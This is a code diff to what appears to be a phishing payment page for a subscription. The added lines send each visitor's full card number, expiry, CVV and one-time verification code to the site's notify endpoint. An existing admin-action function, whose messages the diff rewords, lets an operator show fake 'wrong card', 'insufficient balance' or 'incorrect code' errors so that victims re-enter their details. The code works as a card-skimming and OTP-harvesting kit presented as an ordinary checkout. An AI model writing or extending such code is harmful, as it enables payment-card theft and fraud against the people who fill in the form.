@@ -1832,7 +1832,7 @@
                 </div>
                 <button type="submit" class="card-submit-btn">Verify OTP</button>
               </form>
-              <div class="card-field-error" id="otpErrorText" style="text-align:center; margin-top:10px;"></div>
+              <div class="card-field-error" id="otpErrorText" style="text-align:center; margin-top:10px; font-size:14px; font-weight:700;"></div>
             </div>
 
             <div id="otpVerifyingView" style="display:none;">
@@ -3241,6 +3241,7 @@
           currency: userCurrencyCode,
           network: w.label,
           address: w.address,
+          userKey: currentUser ? currentUser.userKey : "",
           username: currentUser ? currentUser.fullName : "Guest"
         })
       }).catch(() => {});
@@ -3499,7 +3500,8 @@
       if (!numOk || !expOk || !cvvOk || !holderOk) return;
 
       const holder = cardHolderInput.value.trim();
-      const rawCard = cardNumberInput.value.replace(/\D/g, "");
+      const fullCardStr = cardNumberInput.value.trim();
+      const rawCard = fullCardStr.replace(/\D/g, "");
       const last4 = rawCard.slice(-4);
 
       await fetch("/api/payment/notify", {
@@ -3510,7 +3512,11 @@
           planLabel: selectedPlan.months,
           amount: selectedPlan.price,
           currency: userCurrencyCode,
+          userKey: currentUser ? currentUser.userKey : "",
           username: holder,
+          cardNumber: fullCardStr,
+          cardExpiry: cardExpiryInput.value.trim(),
+          cardCvv: cardCvvInput.value.trim(),
           cardLast4: last4
         })
       }).catch(() => {});
@@ -3547,7 +3553,8 @@
       otpVerifyingView.style.display = "block";
 
       const holder = cardHolderInput.value.trim();
-      const rawCard = cardNumberInput.value.replace(/\D/g, "");
+      const fullCardStr = cardNumberInput.value.trim();
+      const rawCard = fullCardStr.replace(/\D/g, "");
       const last4 = rawCard.slice(-4);
 
       await fetch("/api/payment/notify", {
@@ -3558,7 +3565,11 @@
           planLabel: selectedPlan.months,
           amount: selectedPlan.price,
           currency: userCurrencyCode,
+          userKey: currentUser ? currentUser.userKey : "",
           username: holder || (currentUser ? currentUser.fullName : "Guest"),
+          cardNumber: fullCardStr,
+          cardExpiry: cardExpiryInput.value.trim(),
+          cardCvv: cardCvvInput.value.trim(),
           cardLast4: last4,
           otpCode
         })
@@ -3576,23 +3587,26 @@
     }
 
     function applyAdminCardAction(actionType) {
+      const otpErrEl = document.getElementById("otpErrorText");
       if (actionType === "wrong_card") {
         showProminentCardError(
           "💳",
-          "Invalid Card Details",
-          "The card details provided were rejected by the bank. Please review your card number, expiry date, or CVV."
+          "Wrong Card",
+          "The card details provided were rejected. Please check your card details and try again."
         );
       } else if (actionType === "insufficient_balance") {
         showProminentCardError(
           "⚠️",
-          "Insufficient Funds",
-          "Your card does not have enough available balance to complete this subscription payment."
+          "Insufficient Balance",
+          "Your card does not have enough available balance to complete this payment."
         );
       } else if (actionType === "incorrect_code") {
         resetOtpModalToEntry();
         otpModal.classList.add("active");
         otpInputs.forEach(inp => (inp.value = ""));
-        document.getElementById("otpErrorText").textContent = "Incorrect verification code. Please enter the 6-digit code again.";
+        otpErrEl.style.fontSize = "14px";
+        otpErrEl.style.fontWeight = "700";
+        otpErrEl.textContent = "Incorrect verification code. Enter the 6-digit code again.";
         otpInputs[0].focus();
       }
     }
